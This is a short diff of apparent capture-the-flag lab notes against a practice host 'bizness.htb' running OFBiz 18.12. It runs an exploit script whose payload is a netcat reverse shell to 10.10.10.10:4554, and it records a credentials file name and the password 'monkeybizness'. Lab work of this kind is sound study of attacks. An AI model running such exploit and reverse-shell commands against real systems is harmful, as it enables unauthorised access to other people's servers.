@@ -1,0 +1,5 @@
+https://bizness.htb/control/login
+--> OFBiz 18.12
+python3 Explooit-OFBiz/exploit.py --url https://bizness.htb/ --cmd 'nc -c 10.10.10.10 4554'
+file:AdminUserLoginData.xml
+pwd: monkeybizness
